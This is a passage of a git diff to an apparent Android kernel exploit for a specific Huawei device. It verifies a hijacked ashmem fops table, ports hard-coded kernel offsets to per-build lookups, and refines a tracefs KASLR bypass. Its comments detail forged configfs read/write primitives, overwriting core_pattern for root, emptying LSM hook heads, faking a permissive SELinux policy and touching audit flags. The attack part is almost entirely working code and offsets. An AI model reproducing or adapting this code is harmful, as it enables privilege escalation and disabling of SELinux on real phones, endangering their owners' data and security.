++            snprintf(path, sizeof(path), "/dev/%s", de->d_name);
++            fd = open(path, O_RDWR | O_CLOEXEC);
++            if (fd >= 0) {
++              errno = 0;
++              long lr = lseek(fd, 0, SEEK_SET);
++              int le = errno;
++              /* ASHMEM_SET_NAME: real ashmem_ioctl -> 0; a NULL (hijacked)
++               * fops table -> -ENOTTY without any indirect call. */
++              char nm[256];
++              memset(nm, 0, sizeof(nm));
++              strcpy(nm, "vf");
++              errno = 0;
++              long ir = ioctl(fd, 0x40087701UL, nm);
++              int ie = errno;
++              pr_success("VERIFY_FOPS path=%s fd=%d lseek_ret=%ld errno=%d ioctl_ret=%ld "
++                         "ioctl_errno=%d\n",
++                         path, fd, lr, le, ir, ie);
++              close(fd);
++              break;
++            }
++          }
++          closedir(dh);
++        }
++        if (fd < 0) {
++          pr_warning("VERIFY_FOPS: no openable /dev/ashmem* errno=%d\n", errno);
++        }
++        atomic_store(&exploit_abort, 1);
++      }
+       if (getenv("STOP_AFTER_STAMP")) {
+         /* Bisect gate: stop right after the rb-write trigger, before the CFI
+          * stage.  Lets us tell "the stamp/trigger leaves the kernel in a bad
+@@ -263,3 +396,7 @@ int run_exploit(int argc, char **argv) {
+   }
+   return exploit_ok ? 0 : 1;
+ }
++
++
++
++
+diff --git a/src/targets/WLZ-AN00/preload.c b/src/targets/WLZ-AN00/preload.c
+index 68022ea..943bb98 100644
+--- a/src/targets/WLZ-AN00/preload.c
++++ b/src/targets/WLZ-AN00/preload.c
+@@ -72,6 +72,7 @@ __attribute__((constructor)) static void load(void) {
+   started = 1;
+   set_unbuffer();
+   open_log();
++  g_log_sync = getenv("EXP_SYNC_LOG") != NULL;
+ 
+   if (poison_same_boot()) {
+     pr_error("previous attempt left ashmem_misc.fops patched in THIS boot; "
+@@ -158,3 +159,4 @@ __attribute__((constructor)) static void load(void) {
+   pr_error("exploit failed after %d attempt(s)\n", ran);
+   _exit(1);
+ }
++
+diff --git a/src/targets/WLZ-AN00/selinux_spoof.c b/src/targets/WLZ-AN00/selinux_spoof.c
+index 1685b4b..332b561 100644
+--- a/src/targets/WLZ-AN00/selinux_spoof.c
++++ b/src/targets/WLZ-AN00/selinux_spoof.c
+@@ -1,5 +1,5 @@
+ /*
+- * selinux_spoof — scratch selection + fake policydb + permissive + sidtab scan
++ * selinux_spoof ? scratch selection + fake policydb + permissive + sidtab scan
+  * + avc flush.
+  * Layer: selinux.
+  * Target-agnostic logic; all device-specific offsets live in target.h.
+@@ -47,7 +47,7 @@ uintptr_t hvc3_scratch(int fd) {
+    * ~310s -> security_compute_av NULL deref).  Isolated padding pages belong
+    * to no object, so the kernel never writes them.  Highest first. */
+   static const uintptr_t scr_prefer[] = {
+-      0x42da000ULL, 0x42d1000ULL, 0x41ac000ULL, 0x41a5000ULL, 0x4196000ULL, 0x418e000ULL,
++      0x4325000ULL, 0x4326000ULL, 0x420d000ULL, 0x420e000ULL, 0x406d000ULL, 0x406e000ULL,
+   };
+   for (size_t i = 0; i < sizeof(scr_prefer) / sizeof(scr_prefer[0]); i++) {
+     uintptr_t va = canon_addr(KIMAGE_TEXT_BASE + scr_prefer[i]);
+@@ -836,4 +836,5 @@ int scan_sidtab(int fd, struct resolved_sids *res) {
+              res->shell, res->shell_exec, res->block_dev, res->sys_data_root,
+              res->sys_data, res->tmpfs, res->sys_file, res->vendor_file);
+   return res->shell > 0;
+-}
+\ No newline at end of file
++}
++
+diff --git a/src/targets/WLZ-AN00/slide.c b/src/targets/WLZ-AN00/slide.c
+index 2209efc..a59b21a 100644
+--- a/src/targets/WLZ-AN00/slide.c
++++ b/src/targets/WLZ-AN00/slide.c
+@@ -28,6 +28,30 @@ static const struct slide_sym slide_syms[] = {
+ #define SLIDE_MAX_SITES 32
+ #define SLIDE_MAX_CALLERS 24
+ 
++/* NOH port: the tracepoint id and the symbol sizes are per-build.  Read the id
++ * from tracefs instead of trusting the WLZ constant. */
++static uint16_t g_slide_event_id = SLIDE_TRACEFS_EVENT_ID;
++
++static void slide_load_event_id(void) {
++  int fd = open(SLIDE_TRACEFS_ROOT "/events/sched/sched_blocked_reason/id",
++                O_RDONLY | O_CLOEXEC);
++  if (fd < 0) {
++    return;
++  }
++  char buf[32];
++  ssize_t n = read(fd, buf, sizeof(buf) - 1);
++  close(fd);
++  if (n <= 0) {
++    return;
++  }
++  buf[n] = 0;
++  long v = strtol(buf, NULL, 10);
++  if (v > 0 && v < 65536) {
++    g_slide_event_id = (uint16_t)v;
++    pr_info("slide: tracepoint id=%ld (built-in %d)\n", v, SLIDE_TRACEFS_EVENT_ID);
++  }
++}
++
+ struct slide_site {
+   int sym;
+   uint64_t site_off; /* link offset of the reported wchan */
+@@ -198,7 +222,7 @@ static void slide_raw_counts(const unsigned char *page, size_t page_len,
+     }
+     uint16_t event_id = 0;
+     memcpy(&event_id, page + record, sizeof(event_id));
+-    if (event_id == SLIDE_TRACEFS_EVENT_ID && record_len >= 24) {
++    if (event_id == g_slide_event_id && record_len >= 24) {
+       uint64_t caller = 0;
+       memcpy(&caller, page + record + 16, sizeof(caller));
+       if ((caller >> 48) == 0xffff) {
+@@ -284,6 +308,7 @@ static int slide_leak_from_tracefs(void) {
+       }
+     }
+   }
++  slide_load_event_id();
+   slide_tracefs_write(buffer_kb, SLIDE_BUFFER_KB);
+   if (!slide_tracefs_write(tracing_on, "0") || !slide_tracefs_write(event_enable, "1") ||
+       !slide_tracefs_write(tracing_on, "1")) {
+@@ -298,11 +323,16 @@ static int slide_leak_from_tracefs(void) {
+   /* Let the kworker/rcu storm fill the ring with blocked_reason records. */
+   usleep(SLIDE_SAMPLE_USEC);
+ 
+-  struct slide_site sites[SLIDE_MAX_SITES];
+-  int nsites = slide_collect_sites(sites, SLIDE_MAX_SITES);
++  /* NOH port: freeze the ring FIRST, then read the text view and drain the raw
++   * pipes.  Reading the text while tracing is still on lets new records overwrite
++   * the ones we then drain, so the two views describe different event sets and
++   * the (site, caller) vote scatters. */
+   slide_tracefs_write(tracing_on, "0");
+   slide_tracefs_write(event_enable, "0");
+ 
++  struct slide_site sites[SLIDE_MAX_SITES];
++  int nsites = slide_collect_sites(sites, SLIDE_MAX_SITES);
++
+   struct slide_caller callers[SLIDE_MAX_CALLERS];
+   int ncallers = slide_collect_callers(callers, SLIDE_MAX_CALLERS);
+ 
+diff --git a/src/targets/WLZ-AN00/target.h b/src/targets/WLZ-AN00/target.h
+index 1effd93..86d25e3 100644
+--- a/src/targets/WLZ-AN00/target.h
++++ b/src/targets/WLZ-AN00/target.h
+@@ -1,6 +1,8 @@
+ #ifndef OFFSET_H
+ #define OFFSET_H
+ 
++#include "target_rt.h"
++
+ /*
+  * WLZ-AN00 HW5.10.43
+  * Kernel Target Offsets
+@@ -25,53 +27,53 @@
+ /* 39-bit VA, 4K pages, sizeof(struct page)=64:
+  *   VMEMMAP_SIZE = ((_PAGE_END(39) - PAGE_OFFSET) >> (12-6)) = 0x100000000
+  *   VMEMMAP_START = -VMEMMAP_SIZE - SZ_2M = 0xfffffffefde00000
+- * (the old 0xfffffffeffe00000 was 32 MiB too high — the b0q §4c bug.) */
++ * (the old 0xfffffffeffe00000 was 32 MiB too high ? the b0q ?4c bug.) */
+ #define VMEMMAP_START 0xfffffffefde00000ULL
+ 
+ /* ---- ashmem dispatch functions (CFI jump targets for v5.10 ARM64 Android) ---- */
+-#define ASHMEM_MISC_FOPS_OFF 0x03b02ac8ULL /* &ashmem_misc.fops */
+-#define ASHMEM_FOPS_OFF 0x02ed3490ULL      /* &ashmem_fops           */
++#define ASHMEM_MISC_FOPS_OFF tgt_off(TGT_ASHMEM_MISC_FOPS_OFF) /* &ashmem_misc.fops */
++#define ASHMEM_FOPS_OFF tgt_off(TGT_ASHMEM_FOPS_OFF)      /* &ashmem_fops           */
+ 
+ /* Function addresses (raw entry points) */
+-#define ASHMEM_IOCTL_OFF 0x0110f754ULL        /* ashmem_ioctl           */
+-#define ASHMEM_COMPAT_IOCTL_OFF 0x01110310ULL /* compat_ashmem_ioctl    */
+-#define ASHMEM_MMAP_OFF 0x0111035cULL         /* ashmem_mmap            */
+-#define ASHMEM_OPEN_OFF 0x01110588ULL         /* ashmem_open            */
+-#define ASHMEM_RELEASE_OFF 0x01110618ULL      /* ashmem_release         */
+-#define ASHMEM_SHOW_FDINFO_OFF 0x01110784ULL  /* ashmem_show_fdinfo     */
++#define ASHMEM_IOCTL_OFF tgt_off(TGT_ASHMEM_IOCTL_OFF)        /* ashmem_ioctl           */
++#define ASHMEM_COMPAT_IOCTL_OFF tgt_off(TGT_ASHMEM_COMPAT_IOCTL_OFF) /* compat_ashmem_ioctl    */
++#define ASHMEM_MMAP_OFF tgt_off(TGT_ASHMEM_MMAP_OFF)         /* ashmem_mmap            */
++#define ASHMEM_OPEN_OFF tgt_off(TGT_ASHMEM_OPEN_OFF)         /* ashmem_open            */
++#define ASHMEM_RELEASE_OFF tgt_off(TGT_ASHMEM_RELEASE_OFF)      /* ashmem_release         */
++#define ASHMEM_SHOW_FDINFO_OFF tgt_off(TGT_ASHMEM_SHOW_FDINFO_OFF)  /* ashmem_show_fdinfo     */
+ 
+ /*
+- * configfs — v5.10 uses old .read/.write API, not .read_iter/.write_iter.
++ * configfs ? v5.10 uses old .read/.write API, not .read_iter/.write_iter.
+  * The arbitrary-READ primitive forges configfs_buffer->page (off 16) and
+  * ->count (off 0, = ASHMEM_PREFIX_COUNT from the fixed name prefix), so the
+  * .read slot MUST be configfs_read_file (text path, consumes page/count).
+  * configfs_read_bin_file consumes ->bin_buffer (left NULL on reads) and
+- * returns 0 — using it in the .read slot causes "cfi misc_fops mismatch
++ * returns 0 ? using it in the .read slot causes "cfi misc_fops mismatch
+  * ret=0 read=0".
+  * The arbitrary-WRITE primitive forges ->bin_buffer/->bin_buffer_size, so the
+  * .write slot MUST be configfs_write_bin_file.
+  * Populate .read/.write (FOPS_READ_OFF=0x10, FOPS_WRITE_OFF=0x18).
+  */
+-#define CONFIGFS_READ_ITER_OFF 0x005931ccULL      /* configfs_read_file      */
+-#define CONFIGFS_BIN_WRITE_ITER_OFF 0x005940d0ULL /* configfs_write_bin_file */
++#define CONFIGFS_READ_ITER_OFF tgt_off(TGT_CONFIGFS_READ_ITER_OFF)      /* configfs_read_file      */
++#define CONFIGFS_BIN_WRITE_ITER_OFF tgt_off(TGT_CONFIGFS_BIN_WRITE_ITER_OFF) /* configfs_write_bin_file */
+ 
+-#define COPY_SPLICE_READ_OFF 0x004d9310ULL /* generic_file_splice_read */
+-#define NOOP_LLSEEK_OFF 0x00466cf0ULL      /* noop_llseek              */
++#define COPY_SPLICE_READ_OFF tgt_off(TGT_COPY_SPLICE_READ_OFF) /* generic_file_splice_read */
++#define NOOP_LLSEEK_OFF tgt_off(TGT_NOOP_LLSEEK_OFF)      /* noop_llseek              */
+ 
+ /* ---- Kernel data objects ---- */
+-/* init_task — VERIFIED against the image at 0xffffffc0134947c0:
++/* init_task ? VERIFIED against the image at 0xffffffc0134947c0:
+  *   +0x7f8 = init_cred (0x34a46a0), +0x810 = "swapper", +0x628 = pid 0.
+  * Do NOT trust firmware/analysis/ts_dwarf.txt here: its task_struct offsets
+  * are 0x200 too large for the shipping build (it wants cred 0x9f8, comm
+  * 0xa08).  kallsyms' 0x34947c0 is the correct value. */
+-#define INIT_TASK_OFF 0x034947c0ULL       /* init_task           */
+-#define ROOT_TASK_GROUP_OFF 0x03c86780ULL /* root_task_group     */
++#define INIT_TASK_OFF tgt_off(TGT_INIT_TASK_OFF)       /* init_task           */
++#define ROOT_TASK_GROUP_OFF tgt_off(TGT_ROOT_TASK_GROUP_OFF) /* root_task_group     */
+ /* s64 memstart_addr (linear-map base shift); read at runtime before any
+  * struct-page arithmetic. */
+ /* task_struct layout from the device DWARF dump (firmware/analysis/
+  * ts_dwarf.txt) and cross-checked against the image: init_task at 0x34945c8
+  * has real_cred/cred = init_cred (0x34a46a0) and comm = "swapper". */
+-#define INIT_CRED_OFF 0x034a46a0ULL
++#define INIT_CRED_OFF tgt_off(TGT_INIT_CRED_OFF)
+ #define INIT_CRED (KIMAGE_TEXT_BASE + INIT_CRED_OFF)
+ /* Real task_struct offsets derived directly from boot_unpack/kernel_Image disassembly
+  * of copy_process() [0xffffffc0100bec9c]:
+@@ -94,7 +96,7 @@
+ #define CRED_SECURITY_OFF 0x78
+ #define CRED_USER_NS_OFF 0x88
+ 
+-#define MEMSTART_ADDR_OFF 0x02620378ULL
++#define MEMSTART_ADDR_OFF tgt_off(TGT_MEMSTART_ADDR_OFF)
+ /* Sparse-mem runtime oracles (all verified present in kallsyms.txt):
+  *   mem_section : `struct mem_section *mem_section[SECTION_ROOT_NR]`
+  *                 (SPARSEMEM_EXTREME: each slot points at a 256-entry chunk)
+@@ -103,8 +105,8 @@
+  * hands us the real vmemmap base instead of the compile-time guess. */
+ #define MEM_SECTION (KIMAGE_TEXT_BASE + MEM_SECTION_OFF)
+ #define MAX_PFN (KIMAGE_TEXT_BASE + MAX_PFN_OFF)
+-#define MEM_SECTION_OFF 0x03dfbc38ULL
+-/* max_pfn lives at 0x3dfa128 in this image (kallsyms' 0x3dfbad0 is stale —
++#define MEM_SECTION_OFF tgt_off(TGT_MEM_SECTION_OFF)
++/* max_pfn lives at 0x3dfa128 in this image (kallsyms' 0x3dfbad0 is stale ?
+  * validated against /proc/zoneinfo `spanned` = 0x820000).  Kirin DRAM starts
+  * at phys 0x80000000, so the *mapped* linear window is
+  * [PAGE_OFFSET + 0x80000000, PAGE_OFFSET + max_pfn*PAGE_SIZE). */
+@@ -114,7 +116,7 @@
+  * max_mapnr happens to equal max_pfn on this arm64 build (PHYS_PFN_OFFSET=0),
+  * so the pipe physrw bound was not obviously broken, but the symbol was
+  * wrong. */
+-#define MAX_PFN_OFF 0x03dfbad0ULL
++#define MAX_PFN_OFF tgt_off(TGT_MAX_PFN_OFF)
+ #define WLZ_DRAM_PHYS_BASE 0x0000000080000000ULL
+ /* struct memblock: {bool bottom_up; ulong current_limit; memblock_type memory;
+  *                   memblock_type reserved;}
+@@ -123,30 +125,30 @@
+  * struct memblock_region: {phys_addr_t base; phys_addr_t size; ulong flags;
+  *                          int nid;}  (32 bytes)
+  * Only memblock.memory describes what the linear map covers. */
+-#define MEMBLOCK_OFF 0x038575e8ULL
+-/* char core_pattern[128] — a pipe handler runs as a kernel usermode helper
++#define MEMBLOCK_OFF tgt_off(TGT_MEMBLOCK_OFF)
++/* char core_pattern[128] ? a pipe handler runs as a kernel usermode helper
+  * (full root creds); overwriting it is an .data-only write, no linear-map
+  * dereference needed. */
+ /* struct security_hook_heads: one hlist_head per LSM hook, source order, not
+  * randomized.  It spans up to selinux_hooks (0x26210a8), i.e. 0x6b0 bytes; all
+  * of it lives in .data, so emptying it disables every LSM hook (SELinux
+  * included) with plain image writes. */
+-#define SECURITY_HOOK_HEADS_OFF 0x026209f8ULL
++#define SECURITY_HOOK_HEADS_OFF tgt_off(TGT_SECURITY_HOOK_HEADS_OFF)
+ #define SECURITY_HOOK_HEADS_LEN 0x000006b0UL
+ #define SECURITY_HOOK_HEADS (KIMAGE_TEXT_BASE + SECURITY_HOOK_HEADS_OFF)
+ 
+-/* struct list_head slab_caches — every kmem_cache hangs off it, and each
++/* struct list_head slab_caches ? every kmem_cache hangs off it, and each
+  * cache carries size/object_size/oo (order = oo & 0xffff). */
+-#define TASK_STRUCT_CACHEP_OFF 0x03c839c8ULL
+-#define CRED_JAR_SYM_OFF 0x03c846d0ULL
++#define TASK_STRUCT_CACHEP_OFF tgt_off(TGT_TASK_STRUCT_CACHEP_OFF)
++#define CRED_JAR_SYM_OFF tgt_off(TGT_CRED_JAR_SYM_OFF)
+ #define CRED_JAR_SYM (KIMAGE_TEXT_BASE + CRED_JAR_SYM_OFF)
+-#define MM_CACHEP_OFF 0x03c839c0ULL
++#define MM_CACHEP_OFF tgt_off(TGT_MM_CACHEP_OFF)
+ /* .data/.bss window worth dumping (ends at _end = 0x4300000) */
+-#define DATA_DUMP_LO 0x03473000ULL /* _sdata */
+-#define DATA_DUMP_HI 0x042f00f8ULL /* __bss_stop */
+-#define SLAB_CACHES_OFF 0x03854670ULL
++#define DATA_DUMP_LO 0x036c3000ULL /* _sdata */
++#define DATA_DUMP_HI 0x04328910ULL /* __bss_stop */
++#define SLAB_CACHES_OFF tgt_off(TGT_SLAB_CACHES_OFF)
+ 
+-#define CORE_PATTERN_OFF 0x03862d88ULL
++#define CORE_PATTERN_OFF tgt_off(TGT_CORE_PATTERN_OFF)
+ 
+ /* Per-CPU runqueue: rq->curr is the task currently running on that CPU and
+  * lives inside the image mapping (__per_cpu area), so it is readable with the
+@@ -157,8 +159,8 @@
+  *   str x24,[x19,#0xab0]   ; rq->curr = next
+  * and finish_task_switch touches [#0xad0], which is DWARF's prev_mm (@0xae0).
+  * So the real offsets are curr 0xab0 / idle 0xab8 / stop 0xac0. */
+-#define RUNQUEUES_OFF 0x03459a00ULL
+-#define PER_CPU_OFFSET_OFF 0x034835f0ULL
++#define RUNQUEUES_OFF tgt_off(TGT_RUNQUEUES_OFF)
++#define PER_CPU_OFFSET_OFF tgt_off(TGT_PER_CPU_OFFSET_OFF)
+ #define PER_CPU_OFFSET (KIMAGE_TEXT_BASE + PER_CPU_OFFSET_OFF)
+ #define CORE_PATTERN_LEN 128
+ #define MEMBLOCK_MEM_CNT_OFF 0x0010
+@@ -170,10 +172,10 @@
+ #define MEMSTART_ADDR (KIMAGE_TEXT_BASE + MEMSTART_ADDR_OFF)
+ /* Runtime enforce flag = selinux_state.enforcing @ +0x00
+  * (selinux_state @ 0xffffffc00a8cccd8; offset verified via sel_write_enforce's
+- * ldaprb/strb [x22]).  NOT selinux_enforcing_boot (0x02548484) — that one is
++ * ldaprb/strb [x22]).  NOT selinux_enforcing_boot (0x02548484) ? that one is
+  * the boot-time value only; writing it changes nothing at runtime (the
+  * 2026-08-08 device run's umh -EACCES: SELinux stayed enforcing). */
+-#define SELINUX_ENFORCING_OFF 0x03e13ac8ULL /* selinux_state.enforcing */
++#define SELINUX_ENFORCING_OFF tgt_off(TGT_SELINUX_ENFORCING_OFF) /* selinux_state.enforcing */
+ /* selinux_state base (kallsyms: B selinux_state @ 0xffffffc013e13ac8).
+  * This build has CONFIG_SECURITY_SELINUX_DEVELOP=n, so enforcing_enabled()
+  * is the constant `true` and no global permissive switch exists.  Layout
+@@ -185,20 +187,20 @@
+  * at policy+0x238.  The real policy struct comes from pmalloc_aligned() and
+  * is EL2 read-only, so hvc3 copies the policydb header into our own page,
+  * injects a permissive ebitmap there, and repoints state+0x50 at the copy. */
+-#define SELINUX_STATE_OFF 0x03e13ac8ULL
+-#define SELINUX_POLICY_OFF 0x50ULL
++#define SELINUX_STATE_OFF tgt_off(TGT_SELINUX_STATE_OFF)
++#define SELINUX_POLICY_OFF tgt_off(TGT_SELINUX_POLICY_OFF)
+ /* selinux_avc (.bss, 0xffffffc013e12280): avc_cache_threshold u32 @+0,
+  * slots[512] hlist_heads @+8 (AVC_SLOTS_OFF).  hvc3_fake_policydb zeroes the
+  * 512 slot heads after the policydb redirect (drop cached DENIEDs) and the
+  * rootsvc stage pins the threshold huge so permissive decisions stay cached. */
+-#define SELINUX_AVC_OFF 0x03e12280ULL
+-#define AVC_SLOTS_OFF 0x08ULL
+-#define AVC_ACTIVE_NODES_OFF 0x180cULL
++#define SELINUX_AVC_OFF tgt_off(TGT_SELINUX_AVC_OFF)
++#define AVC_SLOTS_OFF tgt_off(TGT_AVC_SLOTS_OFF)
++#define AVC_ACTIVE_NODES_OFF tgt_off(TGT_AVC_ACTIVE_NODES_OFF)
+ /* audit_initialized / audit_enabled (.bss, verified in audit_log_start @0x27056c) */
+-#define AUDIT_INITIALIZED_OFF 0x03df6640ULL
+-#define AUDIT_ENABLED_OFF 0x03df6644ULL
+-#define KMALLOC_CACHES_OFF 0x026204d0ULL    /* kmalloc_caches      */
+-#define ANON_PIPE_BUF_OPS_OFF 0x02e33248ULL /* anon_pipe_buf_ops   */
++#define AUDIT_INITIALIZED_OFF tgt_off(TGT_AUDIT_INITIALIZED_OFF)
++#define AUDIT_ENABLED_OFF tgt_off(TGT_AUDIT_ENABLED_OFF)
++#define KMALLOC_CACHES_OFF tgt_off(TGT_KMALLOC_CACHES_OFF)    /* kmalloc_caches      */
++#define ANON_PIPE_BUF_OPS_OFF tgt_off(TGT_ANON_PIPE_BUF_OPS_OFF) /* anon_pipe_buf_ops   */
+ 
+ /* ---- Convenience macros (absolute addresses) ---- */
+ #define ASHMEM_MISC_FOPS (KIMAGE_TEXT_BASE + ASHMEM_MISC_FOPS_OFF)
+@@ -213,20 +215,20 @@
+ /* ---- kCFI canonical (.cfi_jt) addresses ---------------------------------
+  * CONFIG_CFI_CLANG is on: function pointers called indirectly (fops slots,
+  * work funcs) MUST be the canonical .cfi_jt jump-table entries, NOT the raw
+- * kallsyms addresses — misc_open's f_op->open call panics with
++ * kallsyms addresses ? misc_open's f_op->open call panics with
+  * "CFI failure" otherwise (observed on the live target).
+  * Values recovered by scanning the .cfi_jt region on the running kernel and
+  * cross-checked against the real ashmem_fops table slots. */
+-#define ASHMEM_IOCTL_JT_OFF 0x02428618ULL        /* -> ashmem_ioctl            */
+-#define ASHMEM_COMPAT_IOCTL_JT_OFF 0x0242861cULL /* -> compat_ashmem_ioctl     */
+-#define ASHMEM_MMAP_JT_OFF 0x024229c8ULL         /* -> ashmem_mmap             */
+-#define ASHMEM_OPEN_JT_OFF 0x02428e90ULL         /* -> ashmem_open             */
+-#define ASHMEM_RELEASE_JT_OFF 0x02428e94ULL      /* -> ashmem_release          */
+-#define ASHMEM_SHOW_FDINFO_JT_OFF 0x024127d0ULL  /* -> ashmem_show_fdinfo      */
+-#define ASHMEM_LLSEEK_JT_OFF 0x024117d0ULL       /* real table .llseek (ashmem_llseek) */
+-#define CONFIGFS_READ_FILE_JT_OFF 0x02420c40ULL  /* -> configfs_read_file      */
+-#define CONFIGFS_WRITE_BIN_FILE_JT_OFF 0x02420fc8ULL /* -> configfs_write_bin_file */
+-#define NOOP_LLSEEK_JT_OFF 0x02411768ULL             /* -> noop_llseek             */
++#define ASHMEM_IOCTL_JT_OFF tgt_off(TGT_ASHMEM_IOCTL_JT_OFF)        /* -> ashmem_ioctl            */
++#define ASHMEM_COMPAT_IOCTL_JT_OFF tgt_off(TGT_ASHMEM_COMPAT_IOCTL_JT_OFF) /* -> compat_ashmem_ioctl     */
++#define ASHMEM_MMAP_JT_OFF tgt_off(TGT_ASHMEM_MMAP_JT_OFF)         /* -> ashmem_mmap             */
++#define ASHMEM_OPEN_JT_OFF tgt_off(TGT_ASHMEM_OPEN_JT_OFF)         /* -> ashmem_open             */
++#define ASHMEM_RELEASE_JT_OFF tgt_off(TGT_ASHMEM_RELEASE_JT_OFF)      /* -> ashmem_release          */
++#define ASHMEM_SHOW_FDINFO_JT_OFF tgt_off(TGT_ASHMEM_SHOW_FDINFO_JT_OFF)  /* -> ashmem_show_fdinfo      */
++#define ASHMEM_LLSEEK_JT_OFF tgt_off(TGT_ASHMEM_LLSEEK_JT_OFF)       /* real table .llseek (ashmem_llseek) */
++#define CONFIGFS_READ_FILE_JT_OFF tgt_off(TGT_CONFIGFS_READ_FILE_JT_OFF)  /* -> configfs_read_file      */
++#define CONFIGFS_WRITE_BIN_FILE_JT_OFF tgt_off(TGT_CONFIGFS_WRITE_BIN_FILE_JT_OFF) /* -> configfs_write_bin_file */
++#define NOOP_LLSEEK_JT_OFF tgt_off(TGT_NOOP_LLSEEK_JT_OFF)             /* -> noop_llseek             */
+ 
+ #define ASHMEM_IOCTL_JT (KIMAGE_TEXT_BASE + ASHMEM_IOCTL_JT_OFF)
+ #define ASHMEM_COMPAT_IOCTL_JT (KIMAGE_TEXT_BASE + ASHMEM_COMPAT_IOCTL_JT_OFF)
+@@ -237,18 +239,23 @@
+ #define ASHMEM_LLSEEK_JT (KIMAGE_TEXT_BASE + ASHMEM_LLSEEK_JT_OFF)
+ #define CONFIGFS_READ_FILE_JT (KIMAGE_TEXT_BASE + CONFIGFS_READ_FILE_JT_OFF)
+ #define CONFIGFS_WRITE_BIN_FILE_JT (KIMAGE_TEXT_BASE + CONFIGFS_WRITE_BIN_FILE_JT_OFF)
++/* NOH: configfs_read_file uses buffer->count (asma+0) as the available length;
++ * that field is not controllable through SET_NAME on this vendor struct, so
++ * the forged read always hit EOF.  configfs_read_bin_file uses bin_buffer /
++ * bin_buffer_size instead, which the forged blob does control. */
++#define CONFIGFS_READ_BIN_FILE_JT (KIMAGE_TEXT_BASE + 0x002621b48ULL)
+ #define NOOP_LLSEEK_JT (KIMAGE_TEXT_BASE + NOOP_LLSEEK_JT_OFF)
+ 
+ /* ---- SKB delta (unix sendmsg / alloc_skb_with_frags) ----
+  * GDB-verified on the live b0q kernel (unix_stream_sendmsg+344..432):
+  *   size = min(len-sent, (sk->sk_sndbuf>>1)-64, 36480)   per-skb cap
+- *   head = size - PAGE_ALIGN(size - 0xe80)  →  header_len = 0xe80
+- *   x1=0xe80 (header_len), x2=0x8000 (data_len) → sock_alloc_send_pskb
++ *   head = size - PAGE_ALIGN(size - 0xe80)  ?  header_len = 0xe80
++ *   x1=0xe80 (header_len), x2=0x8000 (data_len) ? sock_alloc_send_pskb
+  * So each skb carries 36480 B: 0xe80 B linear head + one 32 KB order-3 frag
+- * page that receives the user stream at offset 0xe80 — identical to the old
++ * page that receives the user stream at offset 0xe80 ? identical to the old
+  * QEMU GKI kernel.  Payload pointers must be biased by -0xe80 so they land on
+  * their content inside the frag page.  (An earlier "header_len=size/2"
+- * reading mistook the sndbuf>>1 limit for the head size — reverted.) */
++ * reading mistook the sndbuf>>1 limit for the head size ? reverted.) */
+ #ifndef SKB_DATA_DELTA
+ #define SKB_DATA_DELTA (-0xe80LL)
+ #endif
+@@ -256,7 +263,7 @@
+ /* ---- SLIDE KASLR bypass offsets ---- */
+ /*
+  * nfulnl_logger, loggers array, random boot_id data, init_task, root_task_group,
+- * and sysctl_bootid — used by SLIDE KASLR bypass.
++ * and sysctl_bootid ? used by SLIDE KASLR bypass.
+  * NOTE: QEMU uses nokaslr (slide = 0), so SLIDE is only needed for
+  * verification / debugging parity. TraceFS-based slide (SLIDE_TRACEFS_WORKER_CALLER)
+  * targets the return address from worker_thread's bl schedule call site.
+@@ -267,15 +274,15 @@
+ #define SLIDE_USE_FAKE_TASK 1
+ /* The loggers[0][1] "restore" was collateral repair for the b0q rb-write
+  * route.  The exp64/pselect route never touches netfilter loggers, so
+- * writing 1 there would CORRUPT the list node — keep it disabled. */
++ * writing 1 there would CORRUPT the list node ? keep it disabled. */
+ #define SLIDE_TRACEFS_EVENT_ID 60
+ 
+-#define SLIDE_NFULNL_LOGGER_OFF 0x034888d0ULL
+-#define SLIDE_LOGGERS_0_1_OFF 0x03488800ULL         /* &loggers[0][1] */
+-#define SLIDE_RANDOM_BOOT_ID_DATA_OFF 0x03acb880ULL /* &random_table[4].data */
++#define SLIDE_NFULNL_LOGGER_OFF tgt_off(TGT_SLIDE_NFULNL_LOGGER_OFF)
++#define SLIDE_LOGGERS_0_1_OFF tgt_off(TGT_SLIDE_LOGGERS_0_1_OFF)         /* &loggers[0][1] */
++#define SLIDE_RANDOM_BOOT_ID_DATA_OFF tgt_off(TGT_SLIDE_RANDOM_BOOT_ID_DATA_OFF) /* &random_table[4].data */
+ #define SLIDE_INIT_TASK_OFF INIT_TASK_OFF
+ #define SLIDE_ROOT_TASK_GROUP_OFF ROOT_TASK_GROUP_OFF
+-#define SLIDE_SYSCTL_BOOTID_OFF 0x03e39cdcULL /* sysctl_bootid buffer */
++#define SLIDE_SYSCTL_BOOTID_OFF tgt_off(TGT_SLIDE_SYSCTL_BOOTID_OFF) /* sysctl_bootid buffer */
+ 
+ #define SLIDE_NFULNL_LOGGER_IMAGE (KIMAGE_TEXT_BASE + SLIDE_NFULNL_LOGGER_OFF)
+ #define SLIDE_LOGGERS_0_1_IMAGE (KIMAGE_TEXT_BASE + SLIDE_LOGGERS_0_1_OFF)
+@@ -285,10 +292,10 @@
+ #define SLIDE_SYSCTL_BOOTID_IMAGE (KIMAGE_TEXT_BASE + SLIDE_SYSCTL_BOOTID_OFF)
+ 
+ /*
+- * TraceFS worker caller offset — the return address from worker_thread's
++ * TraceFS worker caller offset ? the return address from worker_thread's
+  * bl schedule (0xffffffc00815c244 -> LR = 0xffffffc00815c248).
+  * Used by slide.c to match trace event callers during KASLR bypass.
+- * WARNING: QEMU nokaslr — verify empirically if trace-based slide is used.
++ * WARNING: QEMU nokaslr ? verify empirically if trace-based slide is used.
+  */
+ #define SLIDE_TRACEFS_WORKER_CALLER_OFF                                                  \
+   0x00102ea0ULL /* worker_thread+1424 ret addr after bl schedule */
+@@ -328,10 +335,10 @@
+ #define FAKE_TASK_USAGE_OFF 0x0028       /* &task->usage         */
+ #define FAKE_TASK_PRIO_OFF 0x0124        /* &task->prio          */
+ #define FAKE_TASK_NORMAL_PRIO_OFF 0x012c /* &task->normal_prio   */
+-#define FAKE_TASK_TASK_GROUP_OFF 0x0448  /* &task->sched_task_group */
+-#define FAKE_TASK_PI_LOCK_OFF 0x08d4     /* &task->pi_lock (add x28, x19, #0x8d4) */
+-#define FAKE_TASK_PI_WAITERS_OFF 0x08e8  /* &task->pi_waiters (add x8, x19, #0x8e8) */
+-#define FAKE_TASK_PI_TOP_TASK_OFF 0x08f0 /* &task->pi_top_task (ldr x8, [x19, #2288]) */
++#define FAKE_TASK_TASK_GROUP_OFF 0x0408  /* &task->sched_task_group (NOH = WLZ - 0x40) */
++#define FAKE_TASK_PI_LOCK_OFF 0x0894     /* &task->pi_lock (add x28, x19, #0x8d4) */
